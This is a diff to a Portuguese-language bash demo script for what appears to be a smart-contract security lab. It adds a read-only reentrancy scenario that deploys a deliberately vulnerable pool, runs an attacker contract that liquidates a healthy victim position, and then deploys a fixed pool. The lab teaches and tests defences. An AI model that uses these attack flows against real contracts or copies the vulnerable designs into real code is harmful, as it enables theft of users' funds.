@@ -118,9 +118,10 @@ init_targets() {
   TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
   TARGET[sandwich]=""  # roteador vulneravel/corrigido do mercado criado por quem prepara a vitima
   SWAP_A=""; SWAP_B=""; SWAP_F=""; SWAP_R=""
+  TARGET[ro]=""; RO_L=""; RO_V=0
   TARGET[gov]=""; GOV_T=""; GOV_L=""
   TARGET[liq]=""; LQ_P=""  # mercado de emprestimo + par criados por quem prepara a vitima
-  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault sandwich liq gov; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault sandwich liq gov ro; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
@@ -149,6 +150,12 @@ prepare() {
       local liq; liq="$(cast to-wei 100000)"
       for x in "$SWAP_A" "$SWAP_B"; do send "$w" "$x" 'mint(address,uint256)' "$w" "$liq" >/dev/null; send "$w" "$x" 'approve(address,uint256)' "$t" "$liq" >/dev/null; done
       send "$w" "$t" 'addLiquidity(address,address,uint256,uint256,address)' "$SWAP_A" "$SWAP_B" "$liq" "$liq" "$w" >/dev/null || return 0 ;;
+    ro) # pool de cotas VULNERAVEL + consumidor (ShareLender); a vitima deposita o ETH informado e registra divida de 80%
+      t="$(deploy src/vulnerable/ReadOnlyReentrancyPool.sol:SharePool "$w" 0)" || return 0
+      RO_L="$(deploy src/vulnerable/ReadOnlyReentrancyPool.sol:ShareLender "$w" 0 "$t")" || return 0
+      RO_V="$v"
+      send "$w" "$t" 'deposit()' --value "$v" >/dev/null || return 0
+      send "$w" "$RO_L" 'registerDebt(uint256)' "$(echo "$v*8/10" | bc)" >/dev/null || return 0 ;;
     gov) # token de governanca + flash lender (1.000 GOV) + governor SEM snapshot com o tesouro em ETH; quorum 600 GOV
       GOV_T="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Gov" GOV)" || return 0
       GOV_L="$(deploy src/mocks/SimpleFlashLender.sol:SimpleFlashLender "$w" 0 "$GOV_T" 0)" || return 0
@@ -174,7 +181,8 @@ prepare() {
       t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
   esac
   TARGET[$k]="$t"; VICTIM[$k]="$w"; KIND[$k]=vulneravel
-  if [ "$k" = gov ]; then echo "  Governor pronto: $t com $x ETH de tesouro (token $GOV_T, flash lender com 1.000 GOV, quorum 600). Quem vota pesa o balanceOf NO MOMENTO do voto."
+  if [ "$k" = ro ]; then echo "  Pool pronta: $t (consumidor $RO_L). A wallet $w depositou $x ETH e deve 80% disso: posicao saudavel."
+  elif [ "$k" = gov ]; then echo "  Governor pronto: $t com $x ETH de tesouro (token $GOV_T, flash lender com 1.000 GOV, quorum 600). Quem vota pesa o balanceOf NO MOMENTO do voto."
   elif [ "$k" = liq ]; then echo "  Mercado pronto: MiniLend $t (preco SPOT do par $LQ_P, liquida 100% da divida). A wallet $w sera a vitima (tomadora)."
   elif [ "$k" = sandwich ]; then echo "  Mercado pronto: roteador $t (A=$SWAP_A, B=$SWAP_B, pool 100.000/100.000). A wallet $w sera a vitima (troca 10.000 A)."
   elif [ "$k" = vault ]; then echo "  Vault pronto: $t (token $VTOKEN). A wallet $w sera a vitima (depositante)."
@@ -360,6 +368,16 @@ atk_liq() {
   c1="$(cast call "$l" 'collateralOf(address)(uint256)' "$v" --rpc-url "$RPC_URL" | awk '{print $1}')"
   echo "  Colateral da vitima: $(tkn_of_val "$c0") B -> $(tkn_of_val "$c1") B (vulneravel: quase tudo foi para a Eve; corrigido: reverte 'posicao saudavel')"
 }
+atk_ro() {
+  mark critica "Ataque: reentrancia somente-leitura" "iniciado pelo demo.sh"
+  local p="${TARGET[ro]}" v="${VICTIM[ro]}" atk
+  [ -n "$p" ] && [ -n "$RO_L" ] || { echo "  Sem pool: use 1) Preparar vitima (a wallet escolhida deposita e registra a divida)."; return 0; }
+  echo "  Alvo (${KIND[ro]}): pool $p | consumidor $RO_L | vitima: $v (liquidada? $(cast call "$RO_L" 'liquidated(address)(bool)' "$v" --rpc-url "$RPC_URL"))"
+  atk="$(deploy src/exploits/ReadOnlyReentrancyAttacker.sol:ReadOnlyReentrancyAttacker "$ATTACKER_KEY" 0 "$p" "$RO_L")" || return 0
+  echo "  A Eve deposita o mesmo valor na pool e saca tudo; no callback do saque o price() da pool esta errado e ela liquida a vitima:"
+  send "$ATTACKER_KEY" "$atk" 'attack(address)' "$v" --value "$RO_V" || true
+  echo "  Vitima liquidada? $(cast call "$RO_L" 'liquidated(address)(bool)' "$v" --rpc-url "$RPC_URL")  (vulneravel: true, uma posicao saudavel foi liquidada; corrigido: false, o saque reverte)"
+}
 atk_gov() {
   mark critica "Ataque: governanca por flash loan" "iniciado pelo demo.sh"
   local g="${TARGET[gov]}" atk id
@@ -414,6 +432,13 @@ fix() {
       if [ "$v" = 0 ]; then v="$(cast to-wei 5)"; echo "     Reabastecendo o cofre corrigido com 5 ETH novos, para o teste ter o que proteger."; fi
       echo "  2) Implanta o cofre corrigido (digest com chainId + endereco + nonce)..."
       new="$(deploy src/fixed/SignatureReplayVaultFixed.sol:SignatureReplayVaultFixed "$w" "$v" "$(account_addr 6)")" || return 0 ;;
+    ro)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      echo "  Implanta a pool corrigida (cotas queimadas antes do envio; price() reverte durante um saque) e um consumidor novo; a vitima reabre a posicao."
+      new="$(deploy src/fixed/ReadOnlyReentrancyPoolFixed.sol:SharePoolFixed "$w" 0)" || return 0
+      RO_L="$(deploy src/vulnerable/ReadOnlyReentrancyPool.sol:ShareLender "$w" 0 "$new")" || return 0
+      send "$w" "$new" 'deposit()' --value "$RO_V" >/dev/null || return 0
+      send "$w" "$RO_L" 'registerDebt(uint256)' "$(echo "$RO_V*8/10" | bc)" >/dev/null || return 0 ;;
     gov)
       [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
       echo "  Implanta token com checkpoints + governor com snapshot (voto = saldo no bloco da proposta) e um novo tesouro de 2 ETH."
@@ -512,6 +537,7 @@ while true; do
  9) Sanduiche / slippage   (troca sanduichada por MEV)
  10) Liquidacao abusiva    (preco spot manipulado)
  11) Governanca por flash loan (tesouro tomado por voto emprestado)
+ 12) Reentrancia somente-leitura (view distorcida no callback)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -529,6 +555,7 @@ EOF
     9) submenu sandwich "SANDUICHE / SLIPPAGE" atk_sandwich ;;
     10) submenu liq "LIQUIDACAO ABUSIVA" atk_liq ;;
     11) submenu gov "GOVERNANCA POR FLASH LOAN" atk_gov ;;
+    12) submenu ro "REENTRANCIA SOMENTE-LEITURA" atk_ro ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
